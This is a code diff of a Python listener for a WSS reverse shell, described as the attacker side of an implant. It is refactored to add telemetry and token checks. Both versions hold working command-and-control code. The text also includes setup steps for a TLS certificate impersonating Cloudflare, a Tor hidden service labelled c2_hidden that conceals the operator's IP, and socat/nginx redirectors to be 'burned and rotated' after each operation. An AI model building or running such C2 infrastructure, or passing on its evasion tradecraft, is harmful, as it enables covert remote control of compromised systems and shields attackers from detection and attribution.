@@ -1,96 +1,94 @@
 #!/usr/bin/env python3
-"""
-WSS reverse shell listener (attacker side).
+"""WSS reverse-shell listener (Linux ERS) with sanitized outcome telemetry.
 
-Setup (direct mode):
-  openssl req -x509 -newkey ec -pkeyopt ec_paramgen_curve:prime256v1 \
-    -keyout key.pem -out cert.pem -days 730 -nodes \
-    -subj '/C=US/ST=California/O=Cloudflare Inc/CN=cdn-wss.cloudflare.com'
-  pip install websockets
-  python3 listener.py [port]
+The listener is an *observer*: it forwards operator input and records
+coarse events (session/task windows, output size buckets, prompt/close
+flags) to ``telemetry/<run-id>/events.jsonl``.  It never records command
+text or raw output, and it never lets the analysis layer control a
+session.
 
-Setup (Tor hidden service mode):
-  1. Install Tor: apt install tor
-  2. Add to /etc/tor/torrc:
-       HiddenServiceDir /var/lib/tor/c2_hidden/
-       HiddenServicePort 443 127.0.0.1:443
-  3. sudo systemctl restart tor
-  4. Get your .onion address:
-       sudo cat /var/lib/tor/c2_hidden/hostname
-  5. Update the implant's ENC_DEFAULT_IP with the .onion address
-  6. Run: python3 listener.py [port]
+Setup (direct mode)::
 
-  The implant connects via Tor SOCKS5 -> .onion -> your listener.
-  Your real IP is never exposed to the target OR the Tor network.
+    openssl req -x509 -newkey ec -pkeyopt ec_paramgen_curve:prime256v1 \\
+      -keyout key.pem -out cert.pem -days 730 -nodes \\
+      -subj '/C=US/ST=California/O=Cloudflare Inc/CN=cdn-wss.cloudflare.com'
+    pip install websockets
+    python3 listener.py [port]
 
-Setup (redirector mode):
-  On redirector VPS (disposable):
-    socat TCP-LISTEN:443,fork,reuseaddr TCP:YOUR_REAL_IP:443
-  Or with nginx:
-    stream { server { listen 443; proxy_pass YOUR_REAL_IP:443; } }
-  Update the implant's ENC_DEFAULT_IP to the redirector's IP.
-  Burn and rotate redirectors after each op.
+Setup (Tor hidden service mode): configure the hidden service to forward
+to ``127.0.0.1:443``; when ``/var/lib/tor/c2_hidden/hostname`` exists the
+listener binds loopback automatically.
+
+Telemetry is on by default.  Disable it with ``--no-telemetry``.
 """
 
+from __future__ import annotations
+
+import argparse
 import asyncio
-import ssl
-import sys
 import os
+import sys
+from pathlib import Path
+
+PROJECT_ROOT = Path(__file__).resolve().parents[1]
+if str(PROJECT_ROOT) not in sys.path:
+    sys.path.insert(0, str(PROJECT_ROOT))
 
 try:
-    import websockets
-except ImportError:
-    print("[!] pip install websockets")
+    from analysis.bridge import ListenerConfig, run_listener
+except ImportError as exc:  # pragma: no cover - dependency hint
+    print(f"[!] cannot import analysis package: {exc}")
+    print("    Run from the repository root or keep the analysis/ directory beside ERS/.")
     sys.exit(1)
 
-PORT = int(sys.argv[1]) if len(sys.argv) > 1 else 443
+ONION_HOSTNAME = Path("/var/lib/tor/c2_hidden/hostname")
 
-async def handler(ws):
-    print(f"[*] Shell connected from {ws.remote_address}")
-    loop = asyncio.get_event_loop()
 
-    async def read_stdin():
-        while True:
-            line = await loop.run_in_executor(None, sys.stdin.readline)
-            if not line:
-                break
-            await ws.send(line)
+def parse_args(argv: list[str] | None = None) -> argparse.Namespace:
+    parser = argparse.ArgumentParser(description="ERS WSS listener with outcome telemetry")
+    parser.add_argument("port", nargs="?", type=int, default=443, help="listen port (default 443)")
+    parser.add_argument("--host", default=None,
+                        help="bind address (default: 127.0.0.1 behind Tor, else 0.0.0.0)")
+    parser.add_argument("--cert", default="cert.pem", help="TLS certificate path")
+    parser.add_argument("--key", default="key.pem", help="TLS private key path")
+    parser.add_argument("--token", default=os.environ.get("ERS_LISTENER_TOKEN"),
+                        help="require 'Authorization: Bearer <token>' (or set ERS_LISTENER_TOKEN)")
+    parser.add_argument("--run-id", default=None, help="opaque run identifier for telemetry")
+    parser.add_argument("--telemetry-dir", default=None, help="telemetry root directory")
+    parser.add_argument("--no-telemetry", action="store_true", help="disable JSONL recording")
+    return parser.parse_args(argv)
 
-    async def write_stdout():
-        async for msg in ws:
-            if isinstance(msg, bytes):
-                msg = msg.split(b'\x00', 1)[0]
-                os.write(sys.stdout.fileno(), msg)
-            else:
-                msg = msg.split('\x00', 1)[0]
-                sys.stdout.write(msg)
-                sys.stdout.flush()
 
+def resolve_host(explicit: str | None) -> str:
+    if explicit:
+        return explicit
+    return "127.0.0.1" if ONION_HOSTNAME.exists() else "0.0.0.0"
+
+
+def main(argv: list[str] | None = None) -> None:
+    args = parse_args(argv)
+    host = resolve_host(args.host)
+    if args.host is None:
+        if host == "127.0.0.1":
+            print("[*] Tor hidden-service marker found; binding loopback only.")
+        else:
+            print("[*] No Tor marker; binding all interfaces for lab/direct mode.")
+
+    config = ListenerConfig(
+        host=host,
+        port=args.port,
+        cert=args.cert,
+        key=args.key,
+        token=args.token,
+        telemetry=not args.no_telemetry,
+        run_id=args.run_id,
+        telemetry_dir=args.telemetry_dir,
+    )
     try:
-        await asyncio.gather(read_stdin(), write_stdout())
-    except websockets.ConnectionClosed:
-        print("\n[*] Session recycled, waiting for reconnect...")
+        asyncio.run(run_listener(config))
+    except KeyboardInterrupt:
+        print("\n[*] Listener stopped.")
 
-async def main():
-    ssl_ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
-    ssl_ctx.load_cert_chain("cert.pem", "key.pem")
-
-    print(f"[*] Listening on wss://0.0.0.0:{PORT}/ws")
-    print(f"[*] Proxy modes supported:")
-    print(f"    Mode 0: Direct — implant connects to your IP")
-    print(f"    Mode 1: Tor    — implant connects via Tor to .onion")
-    print(f"    Mode 2: Proxy  — implant connects via SOCKS5 proxy chain")
-
-    # Check if running as Tor hidden service
-    onion_file = "/var/lib/tor/c2_hidden/hostname"
-    if os.path.exists(onion_file):
-        with open(onion_file) as f:
-            onion = f.read().strip()
-        print(f"[*] Tor hidden service: {onion}")
-        print(f"    Set implant's ENC_DEFAULT_IP to this .onion address")
-
-    async with websockets.serve(handler, "0.0.0.0", PORT, ssl=ssl_ctx, process_request=lambda p, h: None):
-        await asyncio.Future()
 
 if __name__ == "__main__":
-    asyncio.run(main())
+    main()
